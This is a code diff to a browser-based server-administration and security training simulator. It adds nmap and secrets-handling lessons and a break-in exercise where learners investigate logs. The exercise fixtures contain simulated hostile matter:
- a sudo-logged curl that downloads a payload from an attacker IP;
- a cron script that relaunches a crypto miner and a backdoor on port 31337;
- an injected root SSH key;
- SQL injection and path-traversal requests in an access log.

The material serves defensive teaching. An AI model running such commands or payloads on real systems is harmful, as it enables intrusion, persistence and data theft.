+    solution: ["cat launch/README.txt", "ssh-copy-id root@launch1", "yes", "launch-day-2026", "ssh root@launch1", "adduser deploy", "deploy-Pa55", "deploy-Pa55", "usermod -aG sudo deploy", "mkdir -p /home/deploy/.ssh", "cp /root/.ssh/authorized_keys /home/deploy/.ssh/", "chown -R deploy:deploy /home/deploy/.ssh", "chmod 700 /home/deploy/.ssh", "nano /etc/ssh/sshd_config", { edit: "/etc/ssh/sshd_config", text: SSHD_HARDENED }, "nano /etc/ssh/sshd_config.d/50-cloud-init.conf", { edit: "/etc/ssh/sshd_config.d/50-cloud-init.conf", text: "PasswordAuthentication no\n" }, "sshd -T | grep -i -E 'permitrootlogin|passwordauthentication'", "sshd -t", "systemctl reload ssh", "ufw allow OpenSSH", "ufw allow 80/tcp", "ufw allow 443/tcp", "ufw enable", "y", "ufw status", "exit", "ssh deploy@launch1", "sudo apt update", "sudo apt install -y docker.io docker-compose-plugin", "sudo usermod -aG docker deploy", "exit", "scp ~/launch/ghcr-token.txt deploy@launch1:", "ssh deploy@launch1", "docker login ghcr.io -u you --password-stdin < ~/ghcr-token.txt", "rm ~/ghcr-token.txt", "sudo mkdir -p /srv/shop", "sudo chown deploy:deploy /srv/shop", "cd /srv/shop", "nano compose.yaml", { edit: "/srv/shop/compose.yaml", text: COMPOSE }, "nano Caddyfile", { edit: "/srv/shop/Caddyfile", text: CADDY }, "nano .env", { edit: "/srv/shop/.env", text: Sim.VPS_ENV }, "chmod 600 .env", "docker compose up -d", "docker compose ps", "mkdir -p /home/deploy/backups", "nano /home/deploy/mycron", { edit: "/home/deploy/mycron", text: CRON }, "crontab /home/deploy/mycron", "exit", `dnsctl add catshop.example A store ${IP}`, "sleep 30", `curl -s https://${DOMAIN}/health`, "timewarp 03:31", "ssh deploy@launch1", "ls -l /home/deploy/backups", "exit", { answer: "22, 80, 443" }]
   });
 }
 
@@ -11844,7 +12167,9 @@ Object.assign(Sim.lessons, {
     ["Listening: is anybody home?", "A program that waits for connections is **listening** on a port. To see who listens where:\n\n```\nsudo ss -tlnp\nState   Local Address:Port   Process\nLISTEN  127.0.0.1:3000       users:((\"node\",pid=812))\nLISTEN  0.0.0.0:22           users:((\"sshd\",pid=401))\n```\n\nThe address in front of the port matters a lot:\n\n- `0.0.0.0:22` means \"accept connections from **anywhere**\"\n- `127.0.0.1:3000` means \"accept connections **only from this same computer**\"\n\nSo in the example above, nobody on the internet can reach the app on port 3000, even with the firewall open. Only programs on the server itself can."],
     ["Read the error: it tells you where to look", "How a connection fails is a big clue:\n\n- **Could not resolve host**: the name couldn't be turned into an IP address. Look at **DNS**.\n- **Connection refused**: the computer answered, but nothing listens on that port for you. The app is down, on another port, or only listening on `127.0.0.1`.\n- **Connection timed out**: no answer at all. Usually a **firewall** silently drops the packets, or the computer is off.\n\n> \"Refused\" is actually good news: it proves the network path works and the computer is up. \"Timed out\" means something in between is blocking you."],
     ["curl -v: see every step", "`curl` makes web requests from the terminal. With `-v` (verbose) it shows each step:\n\n```\n$ curl -v http://localhost:3000/health\n*   Trying 127.0.0.1:3000...\n* Connected to localhost (127.0.0.1) port 3000\n> GET /health HTTP/1.1\n> Host: localhost:3000\n>\n< HTTP/1.1 200 OK\n< Content-Type: application/json\n<\n{\"status\":\"ok\"}\n```\n\n- `*` lines are curl telling you what it's doing (looking up the name, connecting)\n- `>` lines are what **you sent** (the request)\n- `<` lines are what **the server sent back** (the response)\n\nIf it stops at \"Trying...\", it's a network problem. If you get a response with an error code, the network is fine and the app has the problem."]
-  ], cmds: [["ip a · ip r", "your IP addresses · your routes"], ["ping -c 3 host · traceroute host", "does it answer? · the path to it"], ["sudo ss -tlnp", "which programs listen on which ports"], ["curl -v URL", "a web request, showing every step"]] },
+    ["nmap: see your server the way an attacker does", "`ss` shows what listens **from inside** the server. But what matters for security is what can be reached **from outside**. That's what **nmap** checks: it knocks on each port from your laptop and reports what answers.\n\n```\n$ nmap web1\nPORT     STATE     SERVICE\n22/tcp   open      ssh\n80/tcp   open      http\n5432/tcp filtered  postgresql\n```\n\nThe three answers mean:\n\n- **open**: a program listens and the firewall lets you in. Anyone on the internet can talk to it.\n- **closed**: the server answered \"nobody here\". Nothing listens, but the firewall let the knock through.\n- **filtered**: no answer at all. A firewall dropped the knock. This is what you want for anything private.\n\nUseful options:\n\n- `nmap -sV host` also shows **which program and version** answers (for example `OpenSSH 9.6`). Attackers look these up in lists of known bugs, so keep them updated.\n- `nmap -p- host` scans **all 65,535 ports**. A normal scan only checks the 1,000 most common ones, and forgotten admin tools often hide on unusual ports.\n- `nmap -sn 10.0.0.0/24` only asks **which machines are up** on a network, without checking ports.\n\n**The golden rule:** only scan machines you own or have written permission to test. Scanning someone else's servers can be illegal, and their security team will notice."],
+    ["The safe default: open only what you must", "Every open port is a door someone can try. For a web server the list is short: **SSH (22)**, **HTTP (80)** and **HTTPS (443)**. Everything else should be closed or filtered:\n\n- Databases (Postgres 5432, MySQL 3306, Redis 6379) should **never** be open to the internet. Allow them only from the app server's private address.\n- Programs that only the server itself uses should listen on **127.0.0.1**, not `0.0.0.0`.\n- Admin panels and metrics (8080, 9100...) belong behind a VPN, an SSH tunnel or a firewall rule for your address only.\n\nAfter every change, scan again **from outside** to prove it: the port should now say `filtered`."],
+  ], cmds: [["ip a · ip r", "your IP addresses · your routes"], ["ping -c 3 host · traceroute host", "does it answer? · the path to it"], ["sudo ss -tlnp", "which programs listen on which ports"], ["curl -v URL", "a web request, showing every step"], ["nmap host · nmap -sV host", "which ports answer from outside · and which software"], ["nmap -p- host · nmap -sn 10.0.0.0/24", "every port · which machines are up"]] },
   "s2-dns": { min: 12, goal: "Point a domain name at a server, check it with dig, and understand why DNS changes \"take time\".", sections: [
     ["What is DNS?", "People remember names like `catshop.example`. Computers need IP addresses like `203.0.113.10`. **DNS** (Domain Name System) is the internet's phone book: it turns names into addresses.\n\nEvery time you open a website, your computer first asks DNS: \"What is the address of this name?\" Only then can it connect."],
     ["Records: the lines in the phone book", "DNS stores **records**. Each record has a name, a type and a value. The ones you'll use most:\n\n- **A** record: a name → an IPv4 address. `catshop.example → 203.0.113.10`\n- **AAAA** record: the same, for the newer, longer IPv6 addresses\n- **CNAME** record: a name → **another name** (an alias). `www.catshop.example → catshop.example`. To find the address, DNS follows the alias and looks up the A record of the other name.\n- **MX** record: which server receives email for the domain\n- **TXT** record: free text, often used to prove to other services that you own the domain\n\nA CNAME is handy because when the server's IP changes, you only update **one** A record and every alias follows.\n\n> The bare domain itself (`catshop.example`, called the **apex**) can't be a CNAME. Use an A record there, and CNAMEs for names like `www`."],
@@ -12000,8 +12325,9 @@ Object.assign(Sim.lessons, {
     ["What is a VPS?", "A **VPS** (Virtual Private Server) is a server you rent from a hosting company. You get a Linux machine with a public IP address and full control (root access). It costs a few euros a month.\n\nOne VPS running Docker Compose can host a surprising number of real websites. It's simple, cheap, and you can see every moving part."],
     ["The plan", "Three containers, described in one `compose.yaml`:\n\n```\ninternet → caddy (80, 443) → web (3000) → db (5432)\n```\n\n- **caddy** takes visitors on ports 80 and 443 and handles HTTPS\n- **web** is your app, downloaded from the image registry\n- **db** is Postgres, with its data on a volume"],
     ["Step 1: install Docker", "```\nsudo apt update\nsudo apt install -y docker.io docker-compose-plugin\nsudo usermod -aG docker deploy\n```\n\nThe last line lets the `deploy` user run Docker without `sudo`. Group changes only apply to **new** logins, so log out and back in afterwards.\n\n> Being in the `docker` group is almost the same as being root. Only give it to users you trust."],
-    ["Step 2: log in to the registry", "Your app's image is in a private registry (`ghcr.io`). The server needs to log in before it can download it. Never put the token on the command line as an argument: it would be saved in your shell history.\n\n```\necho $TOKEN | docker login ghcr.io -u you --password-stdin\n```\n\n`--password-stdin` reads the token from the pipe instead."],
-    ["Step 3: the compose file", "```\nservices:\n  caddy:\n    image: caddy:2\n    ports:\n      - \"80:80\"\n      - \"443:443\"\n    volumes:\n      - ./Caddyfile:/etc/caddy/Caddyfile\n      - caddy_data:/data\n    restart: unless-stopped\n\n  web:\n    image: ghcr.io/you/catshop:${TAG:-latest}\n    environment:\n      DATABASE_URL: postgres://catshop:meow@db:5432/catshop\n    restart: unless-stopped\n\n  db:\n    image: postgres:16-alpine\n    volumes:\n      - dbdata:/var/lib/postgresql/data\n    restart: unless-stopped\n\nvolumes:\n  dbdata:\n  caddy_data:\n```\n\n(Shortened: the real file also has the database settings and a health check.)\n\n- `${TAG:-latest}` means \"use the variable `TAG` if it's set, otherwise `latest`\". CI uses this later to pick the exact version.\n- `caddy_data` keeps Caddy's certificates, so it doesn't ask for new ones on every restart."],
+    ["Step 2: log in to the registry", "Your app's image is in a private registry (`ghcr.io`). The server needs to log in before it can download it. Never type the token into a command: everything you type is saved in your shell history (`~/.bash_history`), where anyone who gets into the account can read it. Keep it in a file only you can read, and let docker read the file:\n\n```\nscp ~/ghcr-token.txt deploy@vps1:        # from your laptop\ndocker login ghcr.io -u you --password-stdin < ~/ghcr-token.txt\nrm ~/ghcr-token.txt                       # done with it\n```\n\n`--password-stdin` reads the token from the file instead of the command line. Use a **read-only** token: the server only needs to download images, never to push them."],
+    ["Step 3: the compose file", "```\nservices:\n  caddy:\n    image: caddy:2\n    ports:\n      - \"80:80\"\n      - \"443:443\"\n    volumes:\n      - ./Caddyfile:/etc/caddy/Caddyfile\n      - caddy_data:/data\n    restart: unless-stopped\n\n  web:\n    image: ghcr.io/you/catshop:${TAG:-latest}\n    environment:\n      DATABASE_URL: postgres://catshop:${POSTGRES_PASSWORD}@db:5432/catshop\n    restart: unless-stopped\n\n  db:\n    image: postgres:16-alpine\n    volumes:\n      - dbdata:/var/lib/postgresql/data\n    restart: unless-stopped\n\nvolumes:\n  dbdata:\n  caddy_data:\n```\n\n(Shortened: the real file also has the database settings and a health check.)\n\n- `${TAG:-latest}` means \"use the variable `TAG` if it's set, otherwise `latest`\". CI uses this later to pick the exact version.\n- `caddy_data` keeps Caddy's certificates, so it doesn't ask for new ones on every restart."],
+    ["Keep the password out of compose.yaml", "`compose.yaml` gets committed to Git, copied into backups and pasted into chat when you ask for help. A password written in it is a password you have **shared**. So the file only says where the password comes from:\n\n```\nPOSTGRES_PASSWORD: ${POSTGRES_PASSWORD}\n```\n\nand the real value goes in a file called `.env` **next to** `compose.yaml`. Compose reads it by itself:\n\n```\necho \"POSTGRES_PASSWORD=$(openssl rand -hex 24)\" > .env\nchmod 600 .env\n```\n\n- `openssl rand -hex 24` makes a long random password that nobody can guess. Don't invent one.\n- `chmod 600` means only the owner (deploy) can read it. Check with `ls -l .env`: it should start with `-rw-------`.\n- Add `.env` to `.gitignore` so it can never be committed.\n\nThe same idea works everywhere: CI has **secrets**, Kubernetes has **Secrets**, clouds have **secret managers**. The config says *which* secret, the secret store holds the *value*."],
     ["Only the front door is public", "Look at the `ports:` lines: **only Caddy** has them. The app and the database have none, so nobody on the internet can reach them directly. They're only reachable inside the Compose network, by service name.\n\nThe `Caddyfile` sends visitors to the app by its service name:\n\n```\ncatshop.example {\n    reverse_proxy web:3000\n}\n```"],
     ["Step 4: start it and point the domain", "```\ndocker compose up -d\ndocker compose ps\n```\n\nThen change the domain's A record to the VPS's IP address. That's the moment visitors start arriving at the new server. Remember that DNS answers are cached for their TTL, so flush your own cache when testing: `sudo resolvectl flush-caches`."],
     ["Surviving a restart", "Servers restart: security updates, maintenance by the hosting company, crashes. When a server comes back, will your containers start again?\n\nOnly if each service has a **restart policy**:\n\n- `restart: unless-stopped` → starts again after a crash or a server restart, **but stays off if you stopped it yourself**. This is the usual choice.\n- `restart: always` → always starts again, even if you stopped it on purpose\n- no `restart:` line (the default, `no`) → **never** starts again by itself\n\n> A setting you haven't tested is only a hope. Restart the server for real (`sudo reboot`, or `nimbus reboot vps1` in this simulator), wait, and check that the site comes back by itself."]
@@ -14205,7 +14531,7 @@ Sim.exercises = [];
   const EX = x => {
     const base = x.base || Sim.missions.filter(m => m.stage === x.stage).map(m => m.id);
     const set = {
-      id: x.id, stage: x.stage, ex: true, icon: x.icon, title: x.title, xp: x.xp || x.drills.length * 10,
+      id: x.id, stage: x.stage, ex: true, sec: !!x.sec, tag: x.tag, icon: x.icon, title: x.title, xp: x.xp || x.drills.length * 10,
       story: x.story, why: x.why || "", base, tasks: x.drills, hints: [],
       solution: x.drills.flatMap(d => d.sol),
       setup(w) {
@@ -14220,6 +14546,8 @@ Sim.exercises = [];
     };
     Sim.exercises.push(set); return set;
   };
+
+  Sim.exKit = { D, EX, out, task, lap };
 
   /* ================= Stage 0: Terminal & Linux ================= */
   EX({ id: "ex0", stage: 0, icon: "🐧", title: "Linux sandbox",
@@ -14360,6 +14688,10 @@ Sim.exercises = [];
         "The `ip` tool shows addresses (`a`) and the routing table (`r`).",
         "`ip a`, then `ip r`",
         ["ip a", "ip r"], (w, H) => H.ran(/^ip\s+(-4\s+)?a(ddr)?\b/) && H.ran(/^ip\s+r(oute)?\b/), "s2-listening"),
+      D("e2-nmap", "Scanning", "See web1 the way the internet does: scan it from your laptop and list which ports answer",
+        "ss shows what listens from inside a server. nmap knocks on the ports from outside, which is what an attacker sees. Only scan machines you own.",
+        "`nmap web1`, then `nmap -sV web1` to see which software answers",
+        ["nmap web1", "nmap -sV web1"], (w, H) => out(H, /^nmap\b/, /\d+\/tcp\s+open/), "s2-listening"),
       D("e2-dig", "DNS", "Look up the IP address of `shop.catshop.example`, short answer only",
         "dig asks DNS a question. One option trims the answer down to just the value.",
         "`dig +short <name>`",
@@ -14829,6 +15161,330 @@ Sim.exercises = [];
         "Field 9 of an access log line is the status. Filter on it with awk, then count the lines.",
         "`awk '$9 == 500' <file> | wc -l`",
         ["cd ~/incidents/2026-12-01-checkout", "awk '$9 == 500' checkout-access.log | wc -l"], (w, H) => out(H, /awk\b.*\$9.*500.*\|\s*wc\s+-l|grep\b.*500.*\|\s*wc|grep\s+-c.*500/, /^\s*\d+\s*$/m), "s11-postmortem")
+    ] });
+}
+
+/* ===================== Academy: security exercises =====================
+   Three sandboxes where something is wrong and you find it and fix it, like a real security engineer:
+     sec1  The break-in: read the logs, find the attacker, throw them out, close the holes they used
+     sec2  Map your attack surface with nmap: what can the internet see, and close what it shouldn't
+     sec3  Secrets and permissions: files anyone can read or change, root where it isn't needed, old access
+   Everything is written in plain English. All names, people and addresses are made up (documentation IP ranges). */
+{
+  const { D, EX, out } = Sim.exKit;
+  const ME = "198.51.100.7";          // your laptop's public address
+  const ATT = "203.0.113.66";         // the attacker
+  const SQLI = "198.51.100.23";       // the one who attacked the website
+  const KALI = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK3vY8pQx2Lr7mWn0aTtFhZsQe9bXcV4uJ1oPdGk6yHs root@kali";
+  const host = (w, n) => w.hosts[n];
+  const anyFile = (h, name, re) => !!h && Object.keys(h.fs).some(p => Sim.basename(p) === name && h.fs[p].t === "f" && re.test(h.fs[p].c || ""));
+  const unitOn = (h, n) => { const u = h && h.units && h.units[n]; return !!u && u.active === "active"; };
+  // a small deterministic generator, so every sandbox gets the same logs
+  const rng = seed => () => (seed = (seed * 1103515245 + 12345) % 2147483648) / 2147483648;
+  const two = n => String(n).padStart(2, "0");
+  const ts = (d, hh, mm, ss) => `Dec ${String(d).padStart(2)} ${two(hh)}:${two(mm)}:${two(ss)}`;
+  const server = (w, name, o) => {
+    const h = Sim.ensure.vm(w, name, { ip: o.ip, priv: o.priv, vnet: o.vnet, label: o.label });
+    Sim.ensure.deployUser(w, h);
+    if (o.ip) Sim.ensure.etcHosts(w, w.hosts.laptop, name, o.ip);
+    return h;
+  };
+  const listen = (w, h, cmd, ports, o = {}) => Sim.spawn(w, h, { user: o.user || "root", cmd, listen: ports.map(p => ({ port: p, addr: o.addr || "0.0.0.0" })), cpu: o.cpu || 0.2, mem: o.mem || 1.5, banner: o.banner });
+  const nodeUnit = (w, h, name, dir, port, user, desc) => {
+    Sim.ensure.pkg(w, h, "nodejs");
+    if (!FS.get(h, dir + "/server.js")) for (const [p, c] of Object.entries(Sim.catshopFiles())) FS.write(h, `${dir}/${p}`, c, { o: "deploy", g: "deploy" });
+    const t = `[Unit]\nDescription=${desc}\nAfter=network.target\n\n[Service]\nUser=${user}\nWorkingDirectory=${dir}\nExecStart=/usr/bin/node ${dir}/server.js\nEnvironment=PORT=${port}\nRestart=always\n\n[Install]\nWantedBy=multi-user.target\n`;
+    FS.write(h, `/etc/systemd/system/${name}.service`, t);
+    const u = Sim.systemd.unit(h, name); u.loaded = Sim.hash(t); u.loadedText = t; u.enabled = true;
+    Sim.systemd.start(w, h, name);
+  };
+
+  /* ================= sec1: the break-in ================= */
+  const authLog = () => {
+    const r = rng(42), L = [];
+    const users = ["root", "admin", "support", "test", "oracle", "ubuntu", "postgres", "user", "ftp", "git"];
+    L.push(`${ts(1, 17, 2, 11)} bank-web sshd[1102]: Accepted publickey for deploy from ${ME} port 50122 ssh2: ED25519 SHA256:dEvLaPtOpKeY0x9f2c`);
+    L.push(`${ts(1, 17, 2, 11)} bank-web sshd[1102]: pam_unix(sshd:session): session opened for user deploy(uid=1000) by (uid=0)`);
+    L.push(`${ts(1, 18, 40, 3)} bank-web sshd[1201]: Accepted password for support from 198.51.100.20 port 61022 ssh2`);
+    for (let i = 0; i < 5; i++) L.push(`${ts(1, 23, 10 + i, Math.floor(r() * 60))} bank-web sshd[${1300 + i}]: Failed password for invalid user admin from 45.155.205.12 port ${40000 + Math.floor(r() * 9999)} ssh2`);
+    for (let i = 0; i < 3; i++) L.push(`${ts(2, 1, 22 + i, Math.floor(r() * 60))} bank-web sshd[${1400 + i}]: Failed password for root from 92.118.39.40 port ${40000 + Math.floor(r() * 9999)} ssh2`);
+    // the attack: 20 minutes of guessing from one address
+    let pid = 2000;
+    for (let m = 51; m < 72; m++) for (let k = 0; k < 6; k++) {
+      const u = users[Math.floor(r() * users.length)], hh = 2 + Math.floor(m / 60), mm = m % 60;
+      L.push(`${ts(2, hh, mm, Math.floor(r() * 60))} bank-web sshd[${pid++}]: Failed password for ${u === "root" || u === "support" ? "" : "invalid user "}${u} from ${ATT} port ${30000 + Math.floor(r() * 30000)} ssh2`);
+    }
+    L.push(`${ts(2, 3, 12, 7)} bank-web sshd[3109]: Accepted password for support from ${ATT} port 52144 ssh2`);
+    L.push(`${ts(2, 3, 12, 7)} bank-web sshd[3109]: pam_unix(sshd:session): session opened for user support(uid=1001) by (uid=0)`);
+    L.push(`${ts(2, 3, 14, 22)} bank-web sudo:  support : TTY=pts/1 ; PWD=/home/support ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash sysadmin`);
+    L.push(`${ts(2, 3, 14, 22)} bank-web useradd[3121]: new user: name=sysadmin, UID=1003, GID=1003, home=/home/sysadmin, shell=/bin/bash, from=/dev/pts/1`);
+    L.push(`${ts(2, 3, 14, 40)} bank-web sudo:  support : TTY=pts/1 ; PWD=/home/support ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo sysadmin`);
+    L.push(`${ts(2, 3, 15, 2)} bank-web sudo:  support : TTY=pts/1 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/curl -s -o /var/tmp/.cache/kswapd0 http://${ATT}/k`);
+    L.push(`${ts(2, 3, 15, 30)} bank-web sudo:  support : TTY=pts/1 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/tee /etc/cron.d/sys-update`);
+    L.push(`${ts(2, 3, 16, 1)} bank-web sudo:  support : TTY=pts/1 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/tee -a /root/.ssh/authorized_keys`);
+    L.push(`${ts(2, 3, 17, 45)} bank-web sshd[3109]: pam_unix(sshd:session): session closed for user support`);
+    L.push(`${ts(2, 3, 41, 10)} bank-web sshd[3302]: Accepted publickey for sysadmin from ${ATT} port 52890 ssh2: ED25519 SHA256:Zm9yZW5zaWNzLWlzLWZ1bg`);
+    L.push(`${ts(2, 3, 41, 10)} bank-web sshd[3302]: pam_unix(sshd:session): session opened for user sysadmin(uid=1003) by (uid=0)`);
+    L.push(`${ts(2, 8, 58, 40)} bank-web sshd[3999]: Accepted publickey for deploy from ${ME} port 50388 ssh2: ED25519 SHA256:dEvLaPtOpKeY0x9f2c`);
+    return L.join("\n") + "\n";
+  };
+  const accessLog = () => {
+    const r = rng(7), L = [], ips = ["198.51.100.40", "198.51.100.41", "203.0.113.90", "192.0.2.15", "192.0.2.33", "198.51.100.77"];
+    const pages = ["/", "/login", "/accounts", "/static/app.css", "/static/app.js", "/api/balance", "/api/transfers", "/help"];
+    const ua = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36";
+    const line = (ip, h, m, s, req, st, size, agent) => `${ip} - - [02/Dec/2026:${two(h)}:${two(m)}:${two(s)} +0000] "${req}" ${st} ${size} "-" "${agent}"`;
+    for (let i = 0; i < 60; i++) { const ip = ips[Math.floor(r() * ips.length)]; L.push(line(ip, 7 + Math.floor(i / 20), (i * 3) % 60, Math.floor(r() * 60), `GET ${pages[Math.floor(r() * pages.length)]} HTTP/1.1`, 200, 512 + Math.floor(r() * 9000), ua)); }
+    // a vulnerability scanner: lots of requests for files that don't exist
+    for (const p of ["/.env", "/wp-login.php", "/phpmyadmin/", "/.git/config", "/admin/", "/backup.zip", "/server-status", "/config.php"]) L.push(line("185.220.101.4", 8, 2, Math.floor(r() * 60), `GET ${p} HTTP/1.1`, 404, 162, "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000)"));
+    // SQL injection and path traversal: someone trying to read the database through the login form
+    const sq = "sqlmap/1.8.2#stable (https://sqlmap.org)";
+    L.push(line(SQLI, 8, 21, 4, "GET /login?user=admin'%20OR%20'1'='1&pass=x HTTP/1.1", 403, 162, sq));
+    L.push(line(SQLI, 8, 21, 9, "GET /accounts?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1", 500, 89, sq));
+    L.push(line(SQLI, 8, 21, 15, "GET /accounts?id=1;%20DROP%20TABLE%20transfers-- HTTP/1.1", 500, 89, sq));
+    L.push(line(SQLI, 8, 22, 1, "GET /static/../../../../etc/passwd HTTP/1.1", 400, 157, sq));
+    for (let i = 0; i < 20; i++) { const ip = ips[Math.floor(r() * ips.length)]; L.push(line(ip, 8, 30 + i, Math.floor(r() * 60), `GET ${pages[Math.floor(r() * pages.length)]} HTTP/1.1`, 200, 512 + Math.floor(r() * 9000), ua)); }
+    return L.join("\n") + "\n";
+  };
+  EX({ id: "sec1", stage: 11, sec: true, tag: "S1", icon: "🛡", title: "Security: the break-in at Paw Bank", base: [],
+    story: `Paw Bank's web server \`bank-web\` is acting strange: it's slow, and the night shift saw logins nobody recognises. You're the security engineer on call. Log in with \`ssh deploy@bank-web\` (you have sudo), read the logs, find out who got in and how, throw them out, and close every door they used. Work like a detective: **look first, then fix**, and write down what you find.`,
+    why: "Real break-ins follow the same story: guess a weak password, become admin, hide a program, make it come back by itself, leave a spare key. Knowing the story tells you where to look.",
+    note: "Sandbox ready. The incident is on bank-web: `ssh deploy@bank-web`. Start with the logs in /var/log.",
+    extra(w) {
+      Sim.ensure.home(w);
+      const h = server(w, "bank-web", { ip: "203.0.113.50", priv: "10.30.1.10", vnet: "pawbank", label: "bank-web (Paw Bank)" });
+      Sim.ensure.user(w, h, "support", { groups: ["sudo"], pw: "Summer2024!" });
+      Sim.ensure.user(w, h, "sysadmin", { groups: ["sudo"] });
+      Sim.ensure.user(w, h, "alice", {});
+      Sim.ensure.authorize(w, h, "support", KALI); Sim.ensure.authorize(w, h, "sysadmin", KALI);
+      FS.mkdir(h, "/root/.ssh", { m: 0o700 }); FS.append(h, "/root/.ssh/authorized_keys", KALI + "\n", { m: 0o600 });
+      FS.write(h, "/var/log/auth.log", authLog(), { m: 0o640, g: "adm" });
+      FS.write(h, "/var/log/nginx/access.log", accessLog(), { m: 0o640, o: "www-data", g: "adm" });
+      // the web server itself
+      listen(w, h, "nginx: master process /usr/sbin/nginx -g daemon on;", [80, 443]);
+      // what the intruder left behind
+      FS.mkdir(h, "/var/tmp/.cache", { m: 0o755 });
+      Sim.writeElf(h, "/var/tmp/.cache/kswapd0", "miner"); Sim.writeElf(h, "/var/tmp/.cache/.sshd", "backdoor");
+      FS.write(h, "/var/tmp/.cache/.update.sh", "#!/bin/sh\n# system update helper\npgrep -f kswapd0 >/dev/null || /var/tmp/.cache/kswapd0 -B -o pool.minexmr.example:4444 --donate-level 1\npgrep -f cache/.sshd >/dev/null || /var/tmp/.cache/.sshd -l 31337\n", { m: 0o755 });
+      FS.write(h, "/etc/cron.d/sys-update", "# keep the system updated\nSHELL=/bin/sh\n*/2 * * * * root /var/tmp/.cache/.update.sh >/dev/null 2>&1\n");
+      Sim.elf.miner({ w, h, user: "root" }, ["-B", "-o", "pool.minexmr.example:4444", "--donate-level", "1"], "/var/tmp/.cache/kswapd0");
+      Sim.elf.backdoor({ w, h, user: "root" }, [], "/var/tmp/.cache/.sshd");
+      // the intruder is still connected
+      Sim.spawn(w, h, { user: "root", cmd: "sshd: sysadmin@pts/1", from: ATT, since: "2026-12-02 03:41", mem: 0.3 });
+      Sim.spawn(w, h, { user: "sysadmin", cmd: "-bash", mem: 0.2 });
+      // the firewall is on, but it lets anyone try SSH
+      h.ufw = { on: true, in: "deny", rules: [{ action: "allow", ports: ["22"], label: "OpenSSH", from: "any" }, { action: "allow", ports: ["80"], label: "80/tcp", from: "any" }, { action: "allow", ports: ["443"], label: "443/tcp", from: "any" }] };
+      h.secBrute = { ip: ATT };
+    },
+    drills: [
+      D("s1-guess", "Reading logs", "Someone is guessing passwords on bank-web. Find the IP address with the most failed logins",
+        "Every SSH login attempt is written to /var/log/auth.log. Failed ones say \"Failed password\". Pick out the IP addresses from those lines and count how often each appears.",
+        "`sudo grep \"Failed password\" /var/log/auth.log | grep -oE \"from [0-9.]+\" | sort | uniq -c | sort -rn | head`",
+        ["ssh deploy@bank-web", "sudo grep \"Failed password\" /var/log/auth.log | grep -oE \"from [0-9.]+\" | sort | uniq -c | sort -rn | head", "exit"],
+        (w, H) => out(H, /Failed|lastb/, new RegExp(ATT.replace(/\./g, "\\.")), "bank-web"), "s1-logs"),
+      D("s1-in", "Reading logs", "Did they get in? Find the account the attacker logged in to successfully",
+        "A successful login says \"Accepted\" in auth.log. Look for Accepted lines that come from the attacker's address.",
+        "`sudo grep Accepted /var/log/auth.log` (or `last`)",
+        ["ssh deploy@bank-web", "sudo grep Accepted /var/log/auth.log", "exit"],
+        (w, H) => out(H, /Accepted|^last\b|sudo last\b/, /support[^\n]*203\.0\.113\.66|203\.0\.113\.66[^\n]*support/, "bank-web"), "s1-logs"),
+      D("s1-sudo", "Reading logs", "Find out what the attacker did as administrator: list the commands they ran with sudo",
+        "Every sudo command is logged with the word COMMAND= and the user who ran it. Filter auth.log for the hacked account's sudo lines.",
+        "`sudo grep \"sudo:\" /var/log/auth.log | grep support`",
+        ["ssh deploy@bank-web", "sudo grep \"sudo:\" /var/log/auth.log | grep support", "exit"],
+        (w, H) => out(H, /sudo|COMMAND/, /COMMAND=\/usr\/sbin\/useradd/, "bank-web"), "s0-perms-procs"),
+      D("s1-online", "Live sessions", "Is the intruder still connected right now? List who is logged in",
+        "Two short commands show the people logged in at this moment, with where they came from.",
+        "`who` or `w`",
+        ["ssh deploy@bank-web", "who", "exit"],
+        (w, H) => out(H, /^(sudo\s+)?(who|w)\b/, /sysadmin/, "bank-web"), "s1-harden"),
+      D("s1-cpu", "Processes", "The server is slow. Find the program that is eating the CPU",
+        "List every process sorted by CPU use, busiest first. Odd names in odd folders (like /var/tmp) are a red flag: real system programs live in /usr.",
+        "`ps aux --sort=-%cpu | head`",
+        ["ssh deploy@bank-web", "ps aux --sort=-%cpu | head", "exit"],
+        (w, H) => out(H, /\b(ps|top|pgrep)\b/, /kswapd0/, "bank-web"), "s1-perf"),
+      D("s1-port", "Processes", "Find the hidden program waiting for connections on an unusual port",
+        "Ask which programs are listening, with their process names (that needs sudo). Ports 22, 80 and 443 are expected here; anything else needs a good reason.",
+        "`sudo ss -tlnp`",
+        ["ssh deploy@bank-web", "sudo ss -tlnp", "exit"],
+        (w, H) => out(H, /\b(ss|netstat|lsof)\b/, /31337/, "bank-web"), "s2-listening"),
+      D("s1-cron", "Persistence", "Find the scheduled job that keeps starting the attacker's programs again",
+        "Attackers make their programs come back after you kill them. Scheduled jobs live in /etc/cron.d, /etc/crontab and each user's crontab.",
+        "`ls /etc/cron.d`, then `cat` the file that doesn't belong. Also try `sudo crontab -l -u root`",
+        ["ssh deploy@bank-web", "ls /etc/cron.d", "cat /etc/cron.d/sys-update", "exit"],
+        (w, H) => out(H, /cron/, /\.update\.sh/, "bank-web"), "s1-cron"),
+      D("s1-clean", "Clean up", "Remove the attacker's programs for good: delete the scheduled job first, then stop both programs, then delete their hidden folder",
+        "Order matters. If you kill the programs first, the scheduled job starts them again within two minutes. Remove the job, then kill, then delete /var/tmp/.cache.",
+        "`sudo rm /etc/cron.d/sys-update`, `sudo pkill -f /var/tmp/.cache/`, `sudo rm -rf /var/tmp/.cache`",
+        ["ssh deploy@bank-web", "sudo rm /etc/cron.d/sys-update", "sudo pkill -f /var/tmp/.cache/", "sudo rm -rf /var/tmp/.cache", "ps aux --sort=-%cpu | head -5", "exit"],
+        w => { const h = host(w, "bank-web"); return !!h && !h.procs.some(p => p.sec) && !FS.get(h, "/var/tmp/.cache") && !(FS.read(h, "/etc/cron.d/sys-update") || "").includes(".cache"); }, "s1-cron"),
+      D("s1-kick", "Accounts", "Throw the intruder out: end the sysadmin session and delete the fake sysadmin account, home folder included",
+        "First stop every process the account owns (that ends its session), then delete the user together with its home folder, so its key goes too.",
